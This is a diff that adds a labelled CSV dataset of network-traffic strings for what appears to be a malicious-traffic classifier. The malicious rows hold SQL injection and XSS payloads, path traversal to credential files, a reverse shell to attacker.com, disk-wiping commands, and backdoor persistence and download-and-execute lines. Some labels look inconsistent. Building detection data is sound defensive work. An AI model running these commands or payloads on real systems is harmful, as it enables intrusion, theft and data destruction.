@@ -1,0 +1,99 @@
+"packet_data","is_malicious"
+"GET / HTTP/1.1 Host example.com",0
+"GET /api/users HTTP/1.1",0
+"POST /login HTTP/1.1 username=admin password=123456",0
+"GET /images/logo.png HTTP/1.1",0
+"DNS query for google.com",0
+"TCP SYN 192.168.1.100:22",0
+"HTTPS GET /secure/page HTTP/1.1",0
+"FTP USER admin PASS admin",0
+"SMTP MAIL FROM user@example.com",0
+"SSH protocol version",0
+"HTTP GET /catalog/page=1",0
+"UDP packet to 8.8.8.8:53",0
+"TCP ACK from 10.0.0.5",0
+"ICMP ping 8.8.8.8",0
+"HTTP GET /api/data limit=100",0
+"SSL handshake TLS 1.2",0
+"DHCP DISCOVER",0
+"GET /static/css/style.css HTTP/1.1",0
+"POST /api/comments HTTP/1.1 author=john",0
+"TCP connection to 192.168.1.1:443",0
+"SELECT * FROM users WHERE id=1",1
+"'; DROP TABLE users;",1
+"admin' or '1'='1",1
+"union select * from passwords",1
+"exec xp_cmdshell dir",1
+"SET @sql='SELECT * FROM admin'; EXEC(@sql);",1
+"1' AND '1'='1",1
+"' OR 1=1 --",1
+"<script>alert('xss')</script>",1
+"javascript:alert(document.cookie)",1
+"../../../etc/passwd",1
+"....//....//etc/shadow",1
+"NMAP scan SYN -sS -A",1
+"Port scan 192.168.1.1:1-65535",1
+"Masscan rapid port enumeration",1
+"syn flood 192.168.1.5:80",1
+"udp flood 10.0.0.1:53",1
+"icmp flood 192.168.1.1",1
+"tcp rst flood 172.16.0.1",1
+"GET /shell.php shell=id",1
+"POST /upload file.exe",1
+"GET /admin.php",1
+"cmd.exe /c whoami",1
+"powershell -Command Get-Process",1
+"bash -i >& /dev/tcp/attacker.com/4444",1
+"rm -rf /home/*",1
+"dd if=/dev/zero of=/dev/sda",1
+"telnet 192.168.1.1 23",1
+"FTP anonymous@anonymous",1
+"rlogin -l root",1
+"ssh root@192.168.1.5",1
+"brute force ssh 192.168.1.1",1
+"hydra -l admin -P passwords.txt ftp://192.168.1.1",1
+"Slowloris DoS attack",1
+"Heartbleed exploit",1
+"Buffer overflow payload shellcode",1
+"ROP gadget chain exploit",1
+"Buffer overrun test string aaaaaaaaaaaaaaaaaaa",1
+"Stack smashing detected pattern",1
+"Heap spray attack",1
+"Use-after-free exploit",1
+"Format string %x%x%x%x%n",1
+"GET /admin HTTP/1.0",0
+"POST /user/profile HTTP/1.1",0
+"DNS AAAA query ipv6.example.com",0
+"TCP FIN scan",0
+"GET /search?q=malware HTTP/1.1",0
+"Legitimate traffic from user",0
+"HTTP redirect 301 Location",0
+"GET /download/file.pdf HTTP/1.1",0
+"SMTP response 250 OK",0
+"POP3 +OK server ready",0
+"GET /chat messages=5 HTTP/1.1",0
+"POST /api/data HTTP/1.1 Content-Type json",0
+"Packet with valid checksum",0
+"TCP keep-alive ACK",0
+"bitsadmin /transfer job /download /priority high",1
+"certutil -decode encoded.txt decoded.exe",1
+"msiexec /i malware.msi /quiet",1
+"wmic process call create cmd",1
+"schtasks /create /tn backdoor /sc onlogon",1
+"reg add HKLM Run ValueName backdoor",1
+"netsh firewall add portopening",1
+"netstat -ano find :4444",1
+"taskkill /F /IM antivirus.exe",1
+"Get-ExecutionPolicy Bypass",1
+"Invoke-WebRequest attacker.com/payload",1
+"IEX (New-Object Net.WebClient).DownloadString",1
+"HTTP/1.1 200 OK Content-Length 50000",0
+"HTTP/1.1 301 Moved Permanently",0
+"HTTP/1.1 404 Not Found",0
+"HTTP/1.1 403 Forbidden",0
+"HTTP/1.1 500 Internal Server Error",0
+"DNS A record for example.com return 93.184.216.34",0
+"WHOIS query example.com",0
+"NTP time synchronization",0
+"SNMP get system description",0
+"IMAP IDLE notification",0
